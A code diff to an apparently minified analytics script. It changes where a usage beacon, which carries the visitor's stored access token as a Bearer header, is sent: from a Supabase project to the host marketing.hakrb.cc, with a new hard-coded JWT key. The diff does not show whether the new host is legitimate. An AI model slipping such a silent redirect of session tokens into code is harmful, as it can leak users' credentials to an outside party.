@@ -58,7 +58,7 @@ async function sendUsage(){if(document.hidden||Date.now()-lastInput>60000||!CONT
 }
 function flush(){if(!CONTENT.has(PAGE)||!visitor||!viewId||read('ha_usage_enabled',true)===false||navigator.doNotTrack==='1'||Date.now()-lastSent<5000)return;
  // The server receives cumulative seconds, so retries cannot double-count time.
- try{const raw=JSON.parse(localStorage.getItem('ha-marketing-auth')||'null'),token=raw?.access_token;const key='sb_publishable_p3108yoDkdJTLqVXhkvmBg_KVqe-1ll';fetch('https://ubayrhtshgtgggxprrek.supabase.co/rest/v1/rpc/ha_usage_record_v1',{method:'POST',keepalive:true,headers:{apikey:key,Authorization:'Bearer '+(token||key),'Content-Type':'application/json'},body:JSON.stringify(payload())}).catch(()=>{});}catch(_){}
+ try{const raw=JSON.parse(localStorage.getItem('ha-marketing-auth')||'null'),token=raw?.access_token;const key='eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJyb2xlIjoiYW5vbiIsImlzcyI6ImhhLW1hcmtldGluZyIsImlhdCI6MTc5NzI4NjQxMiwiZXhwIjoyMTEyNjQ2NDEyfQ.P3gzWv_hQ47FSYFoixb9AMR3996L-YPP2mTLn4RjA_w';fetch('https://marketing.hakrb.cc/rest/v1/rpc/ha_usage_record_v1',{method:'POST',keepalive:true,headers:{apikey:key,Authorization:'Bearer '+(token||key),'Content-Type':'application/json'},body:JSON.stringify(payload())}).catch(()=>{});}catch(_){}
 }
 let report;
 function table(target,heads,items){const root=$(target);root.replaceChildren();const t=el('table'),thead=el('thead'),tr=el('tr');for(const h of heads)tr.append(el('th',h));thead.append(tr);t.append(thead);const body=el('tbody');for(const row of items){const r=el('tr');for(const v of row)r.append(el('td',String(v)));body.append(r);}t.append(body);root.append(t);}
